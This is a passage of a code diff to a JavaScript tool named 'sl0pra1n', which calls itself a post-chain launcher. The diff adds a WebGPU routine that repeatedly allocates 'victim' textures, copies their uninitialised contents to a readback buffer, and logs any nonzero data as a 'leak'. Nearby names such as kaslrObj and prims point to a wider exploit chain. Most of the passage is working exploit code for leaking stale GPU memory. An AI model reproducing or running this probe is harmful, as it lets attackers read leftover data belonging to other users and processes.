+          usage: U.bufferUsage.COPY_DST | U.bufferUsage.MAP_READ
+        });
+        var enc2 = device.createCommandEncoder();
+        enc2.copyTextureToBuffer(
+          { texture: victim, mipLevel: 0, origin: [0, 0, 0] },
+          { buffer: readback, offset: 0, bytesPerRow: rowBytes, rowsPerImage: rows },
+          [W, rows, 1]
+        );
+        device.queue.submit([enc2.finish()]);
+        valErr = await device.popErrorScope();
+        pushed = false;
+        if (valErr) {
+          validationErrors++;
+          gpuLog("iter " + (it + 1) + " validationError: " +
+            ((valErr.constructor && valErr.constructor.name) || "GPUValidationError") + ": " + valErr.message);
+        }
+        if (gpuState.cancel || gpuState.seq !== seq) { cancelled = true; break; }
+        if (lost) break;
+        await readback.mapAsync(U.mapMode.READ);
+        var mapped = new Uint8Array(readback.getMappedRange());
+        iterRes = gpuAnalyzeBytes(mapped);
+        readback.unmap();
+        totalNonzeroWords += iterRes.nonzeroWords;
+        if (iterRes.nonzeroWords > 0) {
+          leakCount++;
+          if (!gpuState.leakPreview) gpuState.leakPreview = iterRes;
+        } else {
+          gpuState.lastPreview = iterRes;
+        }
+        gpuLog("iter " + (it + 1) + "/" + itersReq + ": bytes=" + iterRes.byteLength +
+          " words=" + iterRes.wordCount + " nonzeroWords=" + iterRes.nonzeroWords +
+          " nonzeroBytes=" + iterRes.nonzeroBytes + " first=" + iterRes.firstNonzeroWord +
+          " entropy=" + iterRes.entropy.toFixed(4) + " valErr=" + (valErr ? "yes" : "null") +
+          " leak=" + (iterRes.nonzeroWords > 0 ? "YES" : "no"));
+        if (iterRes.nonzeroWords > 0) {
+          gpuLog("  leak detail: firstWord=0x" + iterRes.firstNonzeroWordHex +
+            " firstNonzeroByte=" + iterRes.firstNonzeroByte + " top=" + iterRes.topBytesText);
+        }
+        gpuUpdateStats({
+          nonzeroWords: iterRes.nonzeroWords,
+          nonzeroBytes: iterRes.nonzeroBytes,
+          firstNonzeroWord: iterRes.firstNonzeroWord,
+          readBytes: iterRes.byteLength,
+          leakCount: leakCount,
+          itersDone: itersDone,
+          entropy: iterRes.entropy,
+          validationErrors: validationErrors,
+          elapsed: gpuNow() - t0,
+          device: lost ? "LOST" : "ok"
+        });
+        gpuRenderPreview(gpuState.leakPreview || gpuState.lastPreview);
+      } catch (eIter) {
+        iterErr = eIter;
+        if (pushed) {
+          try {
+            var pe = await device.popErrorScope();
+            if (pe) {
+              validationErrors++;
+              gpuLog("iter " + (it + 1) + " validationError: " +
+                ((pe.constructor && pe.constructor.name) || "GPUValidationError") + ": " + pe.message);
+            }
+          } catch (ePop) {}
+        }
+        gpuLog("iter " + (it + 1) + " error: " + ((eIter && eIter.message) || eIter));
+      } finally {
+        try { if (victim) victim.destroy(); } catch (eDV) {}
+        try { if (readback) readback.destroy(); } catch (eDR) {}
+        for (var ri = 0; ri < refillTextures.length; ri++) { try { refillTextures[ri].destroy(); } catch (eRT) {} }
+        for (var rj = 0; rj < refillBuffers.length; rj++) { try { refillBuffers[rj].destroy(); } catch (eRB) {} }
+      }
+      if (iterErr) { stoppedAfterError = true; gpuLog("stopping after iteration error"); break; }
+      if (lost) { gpuLog("stopping: device lost"); break; }
+      if (gpuState.cancel || gpuState.seq !== seq) { cancelled = true; break; }
+    }
+    if (gpuState.seq === seq) {
+      if (lost) {
+        gpuLog("summary: device lost (" + (lostInfo ? (lostInfo.reason || "?") + " " + (lostInfo.message || "") : "?") +
+          ") after " + itersDone + " iteration(s)");
+      } else if (cancelled || gpuState.cancel) {
+        gpuLog("summary: cancelled after " + itersDone + " iteration(s)");
+      } else {
+        gpuLog("summary: done iters=" + itersDone + "/" + itersReq + " leaks=" + leakCount +
+          " totalNonzeroWords=" + totalNonzeroWords + " validationErrors=" + validationErrors +
+          " uncaptured=" + uncaptured.length + " elapsed=" + Math.round(gpuNow() - t0) + "ms" +
+          (stoppedAfterError ? " (stopped on error)" : ""));
+      }
+      gpuUpdateStats({ device: lost ? "LOST" : (cancelled || gpuState.cancel ? "stopped" : (fatal ? "error" : "ok")) });
+    }
+  } catch (eFatal) {
+    fatal = eFatal;
+    if (gpuState.seq === seq) gpuLog("fatal: " + ((eFatal && eFatal.stack) || eFatal));
+  } finally {
+    try { if (fillBuffer) fillBuffer.destroy(); } catch (eFB) {}
+    if (device) {
+      try { await device.queue.onSubmittedWorkDone(); } catch (eDone) {}
+    }
+    if (gpuState.device === device) gpuState.device = null;
+    try { if (device) device.destroy(); } catch (eDD) {}
+    if (gpuState.seq === seq) {
+      gpuState.running = false;
+      if (runBtn) runBtn.disabled = false;
+      if (stopBtn) stopBtn.disabled = true;
+      var st = $("gpuStatus");
+      if (st) {
+        st.textContent = fatal
+          ? ("run failed: " + ((fatal && fatal.message) || fatal))
+          : (lost ? "device lost during run — stopped cleanly"
+            : (cancelled || gpuState.cancel ? "run stopped"
+              : ("run done · leaks=" + leakCount + "/" + itersDone + " · nonzeroWords=" + totalNonzeroWords +
+                 " · valErrors=" + validationErrors + " · elapsed=" + Math.round(gpuNow() - t0) + " ms")));
+      }
+      gpuLog("device destroyed; ready for another explicit run");
+    }
+  }
+}
+function gpuStopCheck(seq) {
+  return gpuState.cancel || gpuState.seq !== seq;
 }
 function kaslrObj() {
   var p = prims();
@@ -7348,7 +9599,7 @@ function renderDevice() {
     '<div class="card">' +
       '<div class="about-head">' +
         '<span class="icon icon-settings about-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg></span>' +
-        '<div><div class="about-name">sl0pra1n</div><div class="tiny">Version 3.1 · Post-chain launcher for the held page</div></div>' +
+        '<div><div class="about-name">sl0pra1n</div><div class="tiny">Version 4.0 · Post-chain launcher for the held page</div></div>' +
       '</div>' +
     '</div>' +
     '<div class="card">' +
@@ -8935,10 +11186,23 @@ function bindEvents() {
   var hi = $("homeIndicator");
   if (hi) hi.addEventListener("click", function () { if (activeApp) closeApp(); });
   var ws = $("wStatus");
+  function statusWidgetActivate() {
+    var link = null;
+    try { link = hostCall("getLinkState", null); } catch (e) { link = null; }
+    var connected = !!(link && link.available && (link.connected === true || link.state === "connected"));
+    var offline = !!(isHosted() && link && link.available && !connected);
+    if (offline) {
+      reconnectPendingUntil = Date.now() + 12000;
+      halfReconnectLive();
+      try { refreshConnectionUI(readStatus()); } catch (e2) {}
+      return;
+    }
+    openApp("log", ws);
+  }
   if (ws) {
-    ws.addEventListener("click", function () { openApp("log", ws); });
+    ws.addEventListener("click", statusWidgetActivate);
     ws.addEventListener("keydown", function (e) {
-      if (e.key === "Enter" || e.key === " ") { e.preventDefault(); openApp("log", ws); }
+      if (e.key === "Enter" || e.key === " ") { e.preventDefault(); statusWidgetActivate(); }
     });
   }
   document.addEventListener("keydown", function (e) {
@@ -9044,7 +11308,26 @@ function boot() {
     },
     openApp: openApp,
     closeApp: closeApp,
-    apps: function () { return Object.keys(APP_TITLES); }
+    apps: function () { return Object.keys(APP_TITLES); },
+    gpu: {
+      run: gpuRun,
+      stop: gpuStopRun,
+      state: function () {
+        return {
+          running: gpuState.running, cancel: gpuState.cancel, seq: gpuState.seq,
+          hasLeakPreview: !!gpuState.leakPreview, hasLastPreview: !!gpuState.lastPreview,
+          logCount: gpuState.log.length
+        };
+      },
+      clampRun: gpuClampRun,
+      clampCleanup: gpuClampCleanup,
+      clampState: function () {
+        return {
+          active: !!gpuClampState.active, last: gpuClampState.last,
+          logCount: gpuClampState.log.length
+        };
+      }
+    }
   };
 }
 if (document.readyState === "loading") document.addEventListener("DOMContentLoaded", boot);
